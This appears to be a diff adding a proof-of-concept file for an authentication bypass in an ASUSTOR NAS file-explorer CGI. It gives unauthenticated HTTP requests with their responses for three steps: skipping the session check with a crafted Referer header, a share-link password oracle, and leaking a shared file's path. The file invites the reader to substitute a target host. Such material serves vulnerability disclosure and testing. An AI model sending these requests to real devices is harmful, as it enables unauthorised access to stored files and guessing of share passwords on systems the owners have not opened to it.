@@ -1,0 +1,65 @@
+# AS6404T-F1 PoC - ASUSTOR ADM 4.0.7.RVG1 fileExplorer.cgi missing authentication
+# Target: ADM web interface (TCP/8000 HTTP / TCP/8001 HTTPS by default)
+# All requests below are unauthenticated (no sid, no cookie).
+# Replace nas:8000 with your target host:port.
+
+# ---------------------------------------------------------------------------
+# 1) file_list authentication gate bypass via Referer substring
+# ---------------------------------------------------------------------------
+
+# 1a. Baseline without the crafted Referer: rejected by the authentication gate
+GET /portal/apis/fileExplorer/fileExplorer.cgi?act=file_list&path=/ HTTP/1.1
+Host: nas:8000
+
+# Response:
+# HTTP/1.1 200 OK
+# { "success": false, "error_code": 5000 }
+
+# 1b. Same request with a Referer containing "share_link.cgi": the session
+#     validation in main() is skipped and the file_list handler executes.
+GET /portal/apis/fileExplorer/fileExplorer.cgi?act=file_list&path=/ HTTP/1.1
+Host: nas:8000
+Referer: http://10.0.0.5:8000/portal/apis/fileExplorer/share_link.cgi
+
+# Response (handler-level error proving the gate was bypassed; the handler then
+# requires a share-link context (link parameter plus share cookie) before it
+# will actually list a directory):
+# HTTP/1.1 200 OK
+# { "success": false, "error_code": 5000, "error_msg": "Timer expired (-62)" }
+
+# 1c. Control: a Referer WITHOUT the substring is still rejected
+GET /portal/apis/fileExplorer/fileExplorer.cgi?act=file_list&path=/ HTTP/1.1
+Host: nas:8000
+Referer: http://10.0.0.5:8000/portal/
+
+# Response:
+# { "success": false, "error_code": 5000 }
+
+# ---------------------------------------------------------------------------
+# 2) check_link_password: unauthenticated share-link password oracle
+#    (share link id "testlink1" protected with password Secret123)
+# ---------------------------------------------------------------------------
+
+# Wrong password - distinguishable error:
+GET /portal/apis/fileExplorer/fileExplorer.cgi?act=check_link_password&path=testlink1&password=WRONG HTTP/1.1
+Host: nas:8000
+
+# Response:
+# { "success": false, "error_code": 5014, "error_msg": "Unknown error 217 (-217)" }
+
+# Correct password:
+GET /portal/apis/fileExplorer/fileExplorer.cgi?act=check_link_password&path=testlink1&password=Secret123 HTTP/1.1
+Host: nas:8000
+
+# Response:
+# { "success": true }
+
+# ---------------------------------------------------------------------------
+# 3) get_share_file: unauthenticated disclosure of the link's physical path
+# ---------------------------------------------------------------------------
+
+GET /portal/apis/fileExplorer/fileExplorer.cgi?act=get_share_file&path=testlink1&password=&serverip=10.0.0.5 HTTP/1.1
+Host: nas:8000
+
+# Response:
+# { "success": true, "file": "inside.txt", "path": "/share_test/inside.txt" }
